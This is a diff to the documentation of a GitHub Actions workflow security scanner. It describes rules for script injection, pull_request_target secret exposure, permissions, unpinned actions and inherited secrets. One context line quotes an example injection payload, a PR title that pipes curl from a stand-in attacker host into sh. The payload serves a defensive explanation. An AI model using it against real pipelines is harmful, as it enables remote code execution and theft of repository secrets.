@@ -80,13 +80,16 @@ features:
     details: "An expression interpolated straight into a run: block is executed by the shell. A pull request title of `$(curl attacker.sh | sh)` is not a hypothetical — it is the most exploited pattern in GitHub Actions, and it is one grep away from being found."
   - title: "dangerous-pull-request-target"
     icon: "☢️"
-    details: "pull_request_target, workflow_run and issue_comment run with the base repository's secrets. A job that then checks out the PR author's code, with actions/checkout, gh or git, hands those secrets to a stranger's script."
+    details: "pull_request_target, workflow_run and issue_comment run with the base repository's secrets. A job that then checks out the PR author's code, with actions/checkout, gh or git, hands those secrets to a stranger's script. So does one that runs files from an artifact the author's own run uploaded. Refs are followed through env:, step outputs and job outputs, and an if: that only lets your own people through is understood."
   - title: "excessive-permissions"
     icon: "🔓"
     details: "Flags write-all at workflow or job level, and workflows that declare no top-level permissions: at all — where the default is whatever the repository happens to be set to today."
   - title: "unpinned-action"
     icon: "📌"
-    details: "An action with no version, or pinned to a branch or tag its owner can move under you. Whoever controls that ref controls a step in your pipeline."
+    details: "An action with no version, or pinned to a branch or tag its owner can move under you. Whoever controls that ref controls a step in your pipeline. The same goes for the image a job runs in."
+  - title: "inherited-secrets"
+    icon: "🔑"
+    details: "secrets: inherit on a workflow of another repository hands it every secret you have. List the ones it needs."
   - title: "self-hosted-exposure"
     icon: "🖥️"
     details: "A bare runs-on: self-hosted with no distinguishing labels can pick up jobs from anywhere the runner is registered — including a fork's pull request."
@@ -104,6 +107,16 @@ buddy security --format github       # ::error annotations
 buddy security --ignore missing-timeout,unpinned-action
 buddy security path/to/repo
 ```
+
+Your own actions are checked along with the workflows: every `action.yml` in the
+repository, `.github/actions` included.
+
+An input of an action or a reusable workflow in a `run:` block is a warning
+rather than an error, because it depends on what the caller passes in.
+
+A label only counts as a review when adding one is all that starts the workflow
+(`types: [labeled]`). With `synchronize` among the types, the author can push
+something else after the label was given.
 
 A workflow file that cannot be parsed is reported as `unreadable-workflow`, at
 error severity: no rule could look at it, so it must not count as clean.
